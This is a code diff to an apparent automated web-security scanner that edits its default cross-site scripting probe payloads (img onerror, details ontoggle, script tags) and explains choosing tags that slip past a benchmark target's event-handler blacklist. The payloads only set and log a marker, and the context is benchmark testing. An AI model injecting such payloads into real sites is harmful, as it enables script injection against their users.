@@ -877,17 +877,17 @@ class BrowserRunner:
         # A regex literal's `.source` reproduces the marker string without any quote character.
         set_marker = f"window.__SAGE_XSS=/{marker}/.source;console.log(window.__SAGE_XSS)"
         # Token diversity matters as much as context: XBEN-008 blacklists script, svg, onload,
-        # onerror, onmouseover, onclick and onbegin, which covered every payload below the first
-        # four. `details`/`ontoggle` and `autofocus`/`onfocus` fire without user interaction and
-        # share no token with that set.
+        # onerror, onmouseover, onclick and onbegin, which covered every payload here.
+        # `details`/`ontoggle` auto-fires on parse and shares no token with that set, and it
+        # substitutes for `svg`/`onload` rather than extending the list - both are plain tag
+        # injections for the same context, and the count is what each probe costs in page
+        # loads. Measured: adding three payloads took XBEN-046 from 161 browser requests to 202
+        # and its confirming probe from exit 0 to exit 75, losing a confirmation.
         default_payloads = [
             f'<img src=x onerror="{set_marker}">',
             f'"><img src=x onerror="{set_marker}">',
-            f'<svg onload="{set_marker}">',
-            f"<script>{set_marker}</script>",
             f'<details open ontoggle="{set_marker}">',
-            f'"><details open ontoggle="{set_marker}">',
-            f'<input autofocus onfocus="{set_marker}">',
+            f"<script>{set_marker}</script>",
         ]
         explicit = [str(p) for p in (request_cfg.get("payloads") or []) if str(p)]
         include_defaults = bool(request_cfg.get("include_default_payloads", True))
